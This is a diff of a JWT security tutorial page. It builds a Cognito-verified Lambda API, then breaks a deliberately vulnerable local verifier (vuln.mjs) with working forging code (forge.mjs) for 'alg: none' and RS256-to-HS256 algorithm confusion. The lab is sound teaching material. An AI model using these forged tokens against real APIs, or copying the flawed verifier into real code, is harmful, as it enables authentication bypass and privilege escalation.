@@ -1,12 +1,12 @@
 ---
 title: 'JSON Web Tokens (JWT): Trust, but Verify'
-series: Cloud App Security
+series: Authentication & Cloud Identity
 seriesSlug: cloud-app-security
 chapter: Federation and tokens
 order: 4
 level: Intermediate
-summary: 'Verify JWTs correctly and exploit alg none and algorithm confusion in a local lab.'
-date: '2027-01-25'
+summary: 'Build a real JWT-verifying Lambda API, then break a vulnerable verifier live in your browser with alg: none and algorithm confusion.'
+date: '2026-12-27'
 tier: free
 tags:
   - authentication
@@ -17,59 +17,94 @@ tags:
 draft: true
 ---
 
-## Background: how we got here
+In Session 3, Cognito handed us an access token. Before JWTs, most web apps used opaque random session IDs stored in a central database — so why did cloud architectures embrace self-contained signed JSON tokens?
 
-**What came before:** OIDC delivers identity as a token. Classic web apps instead kept a session on the server and gave the browser a random ID.
+<EvolutionBridge
+  previous="Central session lookups & XML assertions"
+  current="JSON Web Tokens (JWT)"
+  next="Sessions & BFF"
+  securityGap="Opaque tokens forced every microservice to call a central auth store (creating a high-value bottleneck and lateral-movement target), while custom homegrown token formats routinely skipped signatures or mixed signing keys."
+  devReality="In distributed microservices and serverless Lambda functions, hitting a shared Redis/DB on every single API request adds latency, VPC complexity, and tight coupling between teams — and XML SAML assertions are way too big for HTTP Authorization headers."
+  whatChanges="JWTs pack user claims and a cryptographic signature into a compact Base64URL header that any Lambda or API can verify locally in microseconds using the IdP's cached public JWKS."
+  stillOpen="Stateless verification creates two new headaches: you cannot easily revoke a JWT before it expires, and if a browser app stores it in localStorage, any XSS bug can exfiltrate it."
+/>
 
-**Why it wasn't enough:**
+<PlainEnglishExplainer
+  title="Explain it simply: what a JWT actually is"
+  analogy="A JWT is like a laminated backstage pass with three sections printed on it: how it was stamped (Header), your name and expiration time (Payload), and a holographic anti-counterfeit seal (Signature). Anyone can read the text printed on the front — it is NOT encrypted — so you never write secrets on it. Security comes purely from verifying the seal before trusting what is written on the pass."
+  takeaway="Signed is not encrypted. A JWT is just Base64URL-encoded JSON plus a cryptographic signature — and if your server lets the token tell it how to verify that signature, the attacker wins."
+/>
 
-- Every API would need to reach the shared session store.
-- SAML assertions are self-contained, but XML is heavy for HTTP headers.
-
-**What this adds:** a compact, signed JSON format that any service can verify with a public key.
-
-**What it leaves open:** a token is hard to revoke, and anyone who steals it can use it. Where the browser keeps it matters.
-
-```mermaid
-flowchart TD
-    N0["OIDC"] --> N1["JWT"] --> N2["Sessions and BFF"]
-    style N1 stroke-width:4px
-```
-
-## The basics
+## Anatomy of a JWT & verification flow (diagram + walkthrough)
 
 ```mermaid
 flowchart LR
-    I[IdP signs with private key] -->|JWT| C[Client]
-    C -->|Bearer JWT| A[API]
-    I -.->|publishes JWKS| A
-    A --> V{Signature and claims valid?}
-    V -->|Yes| Z[Authorize request]
-    V -->|No| X[401]
+    I["Cognito (Private Key)"] -->|"1. Signs RS256 JWT"| C["Client"]
+    C -->|"2. Authorization: Bearer JWT"| A["Lambda API"]
+    I -.->|"3. Cached Public JWKS"| A
+    A --> V{"Pinned alg + sig + iss + client_id + exp + token_use?"}
+    V -->|"Yes"| Z["Check route permissions (200 / 403)"]
+    V -->|"No"| X["401 Unauthorized"]
 ```
 
-A signed JWT has three Base64URL parts: `header.payload.signature`.
+A JWT is three Base64URL strings joined by dots: `header.payload.signature`. Click through each step below to see every check your API must run:
 
-```json
-{ "alg": "RS256", "kid": "abc123" }
-{ "iss": "https://cognito-idp.../us-west-2_XXXX", "sub": "1f2e...",
-  "client_id": "4h5j...", "token_use": "access", "exp": 1798300000 }
-```
+<FlowExplorer
+  title="From Cognito signature to API authorization"
+  steps={[
+    {
+      title: 'IdP signs with private key',
+      from: 'Cognito (IdP)',
+      to: 'Client',
+      payload: 'eyJhbGciOiJSUzI1NiIsImtpZCI6ImFiYzEyMyJ9.eyJzdWIiOiIxZjJlLi4uIiwidG9rZW5fdXNlIjoiYWNjZXNzIn0.<RS256-sig>',
+      detail: 'Cognito signs header + payload using its secret RSA private key (RS256) and stamps a key ID (kid) in the header so verifiers know which public key to fetch.',
+    },
+    {
+      title: 'Client sends Bearer header',
+      from: 'Client',
+      to: 'Your Lambda API',
+      payload: 'Authorization: Bearer eyJhbGciOiJSUzI1NiIs...',
+      detail: 'The client attaches the access token in the Authorization header. Always parse it strictly (e.g. /^Bearer\\s+(\\S+)$/i) so trailing junk is rejected.',
+      attackNote: 'Never accept an ID token where an API expects an access token — ID tokens are meant for the login client, not backend APIs (check token_use: "access").',
+    },
+    {
+      title: 'API fetches public JWKS',
+      from: 'Your Lambda API',
+      to: 'Cognito JWKS endpoint (cached)',
+      payload: 'GET https://cognito-idp.<region>.amazonaws.com/<pool>/.well-known/jwks.json',
+      detail: 'Your API fetches and caches Cognito’s public keys from the pinned issuer URL (never from a URL inside the untrusted token header!).',
+      attackNote: 'If a library honors untrusted jku/x5u headers from the token, an attacker can point your API at their own public key and sign whatever claims they want.',
+    },
+    {
+      title: 'Verify signature + claims',
+      from: 'Your Lambda API',
+      to: 'aws-jwt-verify',
+      payload: 'Check: pinned alg (RS256), valid signature, iss, client_id/aud, exp, token_use === "access"',
+      detail: 'Only after the cryptographic signature AND every standard claim pass does your API trust claims.sub and cognito:groups.',
+    },
+    {
+      title: 'Authorize the route',
+      from: 'Your Lambda API',
+      to: 'Client',
+      payload: '/me → 200 { sub }  |  /admin without admin group → 403 Forbidden',
+      detail: 'A valid JWT only proves who is calling (401 vs authenticated). Your route still has to check whether that user is allowed to hit /admin (403).',
+    },
+  ]}
+/>
 
-**Signed is not encrypted.** Anyone holding the token can read it, so never put secrets in it.
+## Hands-on: let's build a JWT-verifying Lambda API
 
-| Algorithm | Keys | Use when |
-|---|---|---|
-| HS256 | One shared secret | Issuer and verifier are the same trusted service |
-| RS256 / ES256 | Private signs, public verifies | Many services verify (normal for OIDC) |
+We are extending the `template.yaml` stack from Session 3 by adding a Node.js 24 Lambda Function URL backed by AWS's official `aws-jwt-verify` library.
 
-Public keys are published as a **JWKS**; the `kid` header selects one.
+<LabStep
+  id="part4-sam-api"
+  step={1}
+  title="Add the Lambda API resource to template.yaml"
+  why="AuthType: NONE makes the URL publicly reachable so our code (not AWS IAM) performs Bearer JWT verification. Passing USER_POOL_ID and CLIENT_ID as environment variables pins the exact issuer and app client we trust."
+  expect="No output yet — we'll write the handler code next and deploy together."
+>
 
-A verifier must check: signature, an allow-listed algorithm, `iss`, audience (`aud`, or `client_id` for Cognito access tokens), `exp`, and token type (`token_use`). Then it must still **authorize** the request.
-
-## Developer: build it
-
-Add this under `Resources` in the Part 3 template:
+Add this under `Resources` in `template.yaml`:
 
 ```yaml
   Api:
@@ -83,29 +118,42 @@ Add this under `Resources` in the Part 3 template:
           USER_POOL_ID: !Ref UserPool
           CLIENT_ID: !Ref AppClient
       FunctionUrlConfig:
-        AuthType: NONE   # public URL; the code verifies the JWT
+        AuthType: NONE   # Public URL; our code verifies the JWT
 ```
 
-And under `Outputs`:
+And add this under `Outputs`:
 
 ```yaml
   ApiUrl:
     Value: !GetAtt ApiUrl.FunctionUrl
 ```
 
+</LabStep>
+
+<LabStep
+  id="part4-api-code"
+  step={2}
+  title="Write api/index.mjs and deploy with SAM"
+  why="Notice two key details: CognitoJwtVerifier pins RS256, checks the JWKS for our exact User Pool, and rejects ID tokens (tokenUse: 'access'). In the handler, we parse the Authorization header with a strict case-insensitive regex and enforce group authorization on /admin."
+  expect="Calling curl with your Session 3 ACCESS_TOKEN against <ApiUrl>me returns 200 with your sub UUID. Calling <ApiUrl>admin returns 403 forbidden."
+>
+
+Install `aws-jwt-verify`:
+
 ```bash
 mkdir api && cd api && npm init -y && npm install aws-jwt-verify && cd ..
 ```
 
-`api/index.mjs`:
+Create `api/index.mjs`:
 
 ```js
 import { CognitoJwtVerifier } from 'aws-jwt-verify';
 
+// Pin User Pool, Client ID, and tokenUse='access' so ID tokens and other pools are rejected
 const verifier = CognitoJwtVerifier.create({
   userPoolId: process.env.USER_POOL_ID,
   clientId: process.env.CLIENT_ID,
-  tokenUse: 'access', // rejects ID tokens
+  tokenUse: 'access',
 });
 
 const reply = (statusCode, body) => ({
@@ -115,6 +163,7 @@ const reply = (statusCode, body) => ({
 });
 
 export const handler = async (event) => {
+  // Strictly extract Bearer token (case-insensitive per RFC 9110; rejects trailing garbage)
   const match = (event.headers.authorization ?? '').match(/^Bearer\s+(\S+)$/i);
   if (!match) return reply(401, { error: 'unauthorized' });
   const token = match[1];
@@ -128,6 +177,7 @@ export const handler = async (event) => {
 
   if (event.rawPath === '/me') return reply(200, { sub: claims.sub });
 
+  // Authentication succeeded, now check authorization for /admin
   if (event.rawPath === '/admin') {
     if (!claims['cognito:groups']?.includes('admin'))
       return reply(403, { error: 'forbidden' });
@@ -137,18 +187,30 @@ export const handler = async (event) => {
 };
 ```
 
+Deploy and call `/me`:
+
 ```bash
 sam build && sam deploy
 curl -H "Authorization: Bearer $ACCESS_TOKEN" "<ApiUrl>me"
 ```
 
-A public function URL can be hit by anyone, and unauthenticated traffic still invokes (and can bill) your function. Set a budget alert. For production, consider API Gateway with a JWT authorizer, throttling and WAF.
+</LabStep>
 
-## Security: break it
+## Hands-on: now let's break JWT verification
 
-### Vulnerable lab (run locally only)
+Before running anything locally, play with our live in-browser JWT tamperer below. Try clicking **Attack 1 (`alg: none`)** and **Attack 2 (`RS256 → HS256 Confusion`)**, then flip the verifier to **Pinned RS256** to watch both attacks die with `HTTP 401`.
 
-`vuln.mjs` contains two classic bugs.
+<SecuritySandbox mode="jwt-tamper" />
+
+<LabStep
+  id="part4-local-exploit"
+  step={3}
+  title="Run both JWT exploits locally (vuln.mjs + forge.mjs)"
+  why="Running this on localhost shows the exact two lines that cause catastrophic JWT bypasses: trusting the alg field inside the untrusted header, and feeding an RSA public key into crypto.createHmac() when the attacker asks for HS256."
+  expect="forge.mjs prints 'none 200' and 'confused 200' against localhost:4000. If you send those same two tokens to your real Lambda /admin URL, both return 401."
+>
+
+Save the vulnerable local server as `vuln.mjs` (run locally only!):
 
 ```js
 import http from 'node:http';
@@ -162,9 +224,9 @@ const dec = (s) => JSON.parse(Buffer.from(s, 'base64url'));
 
 function badVerify(token) {
   const [h, p, sig] = token.split('.');
-  const { alg } = dec(h);           // BUG: the attacker picks the algorithm
-  if (alg === 'none') return dec(p); // BUG 1: unsigned tokens accepted
-  if (alg === 'HS256') {             // BUG 2: public key used as HMAC secret
+  const { alg } = dec(h);            // BUG: trusting the attacker's header!
+  if (alg === 'none') return dec(p); // BUG 1: accepts unsigned tokens
+  if (alg === 'HS256') {             // BUG 2: uses the RSA public key as an HMAC secret
     const mac = crypto.createHmac('sha256', publicKey)
       .update(`${h}.${p}`).digest('base64url');
     if (mac === sig) return dec(p);
@@ -183,7 +245,7 @@ http.createServer((req, res) => {
 }).listen(4000, '127.0.0.1');
 ```
 
-### Exploit it (`forge.mjs`)
+Save the exploit as `forge.mjs`:
 
 ```js
 import crypto from 'node:crypto';
@@ -193,7 +255,10 @@ const base = 'http://127.0.0.1:4000';
 const pub = await (await fetch(`${base}/key`)).text();
 const body = enc({ sub: 'attacker', role: 'admin' });
 
+// Forge 1: alg=none with empty signature
 const none = `${enc({ alg: 'none' })}.${body}.`;
+
+// Forge 2: sign HS256 using the server's own public key PEM
 const input = `${enc({ alg: 'HS256' })}.${body}`;
 const confused = `${input}.` +
   crypto.createHmac('sha256', pub).update(input).digest('base64url');
@@ -204,46 +269,46 @@ for (const [name, t] of Object.entries({ none, confused })) {
 }
 ```
 
-Both print `200`. Now send the same forged tokens to your Lambda `/admin`; both should return `401`.
+Run them together:
 
-**The fix:** use a maintained library and pin the accepted algorithm on the server. Never let the token header decide how it is verified.
+```bash
+node vuln.mjs &
+sleep 0.5 && node forge.mjs
+```
 
-### More tests for real APIs
+</LabStep>
 
-| Test | Expected |
-|---|---|
-| Edit a claim, keep the signature | 401 |
-| Expired token | 401 |
-| ID token sent as access token | 401 |
-| Token from another pool or client | 401 |
-| `kid`, `jku` or `x5u` pointing to attacker input | Ignored or rejected |
-| Normal user calls `/admin` | 403 |
-| Token reused after logout | See below |
+## One subtle catch: the revocation gap
 
-### The revocation gap
+Because your Lambda verifies JWTs locally without asking Cognito, **a stolen access token keeps working until `exp` even after the user clicks "Log out"**. Try running a global sign-out in Cognito and calling `/me` with your existing `$ACCESS_TOKEN` — it will still return `200` until those 15 minutes run out! That is why access tokens must stay short-lived (and why high-risk actions check server-side state).
 
-Local signature verification does not ask the IdP whether a token was revoked. Run a global sign-out, then call `/me` with the old access token. It will keep working until `exp`. Mitigate with short lifetimes, and use a server-side check or deny list for high-risk actions.
+<SystemDesignCard
+  title="System design: stateless JWTs vs. stateful sessions"
+  statefulness="Stateless on APIs (caches public JWKS)"
+  latency="Sub-millisecond local signature verification"
+  bestFit="Distributed microservices, Lambda APIs, API Gateways"
+  useWhen={[
+    "Many independent microservices or serverless functions must verify callers without hammering a central auth database.",
+    "You verify tokens at an API Gateway or edge layer using asymmetric RS256/ES256 keys from a cached JWKS.",
+    "Access tokens are kept short-lived (5–15 minutes) so the revocation window stays small.",
+  ]}
+  avoidWhen={[
+    "You need instant global session revocation (e.g. banking logout, immediate compromised-account kill) without adding a server-side deny-list.",
+    "You plan to store sensitive PII or large permission matrices inside the token (JWTs are base64-readable and bloat every HTTP header).",
+    "A browser SPA would store the raw JWT in localStorage — use a BFF + HttpOnly cookie instead (Session 5).",
+  ]}
+  scalingNote="Stateless JWTs shine for horizontal scale because verifying a signature is pure CPU with zero network hops (once JWKS is cached). For high-risk actions (password change, wire transfer), combine short-lived JWTs with a fast Redis revocation/step-up check."
+/>
 
-### Tools
+<SpotTheBug
+  question="Why does RS256 → HS256 algorithm confusion work when a developer passes a public key straight into a generic verify(token, key) call without pinning algorithms?"
+  options={[
+    "Because HS256 uses a symmetric secret, so if the server lets the token header switch verification to HS256, the server hashes using the public key bytes — which the attacker already knows and can sign with too.",
+    "Because Base64URL automatically strips RSA signatures when HS256 is selected.",
+    "Because Lambda caches the private key in /tmp.",
+  ]}
+  correctIndex={0}
+  explanation="Public keys are public by design! When a verifier obeys alg: HS256 from the token header and passes the RSA public key as the HMAC secret, anyone who can download your public key (or JWKS) can compute a valid HMAC signature for arbitrary admin claims."
+/>
 
-- **jwt_tool**: automated JWT tampering tests.
-- **Burp JWT Editor**: modify and re-sign tokens in Burp.
-- **hashcat** (mode 16500): audit the strength of your own HS256 secrets.
-- **Semgrep**: find decode-without-verify code in CI.
-
-Avoid pasting production tokens into online decoders.
-
-## Hardening checklist
-
-- [ ] Algorithm allow-list, library verification
-- [ ] Issuer, audience/client, expiry and token type checked
-- [ ] Authorization on every route and every object
-- [ ] Short-lived access tokens
-- [ ] Tokens never logged
-- [ ] Negative tests (forged, expired, wrong type) in CI
-
-Further reading: RFC 7519 (JWT) and RFC 8725 (JWT Best Current Practices).
-
----
-
-**Next:** [Part 5: Sessions and BFF](/tutorials/cloud-app-security/05-sessions-bff)
+**Why we aren't done yet:** Even a perfectly verified JWT is dangerous if a browser app dumps it into `localStorage` where any XSS script can steal it. In Session 5, let's build a **Backend-for-Frontend (BFF)** so tokens never touch the browser at all!
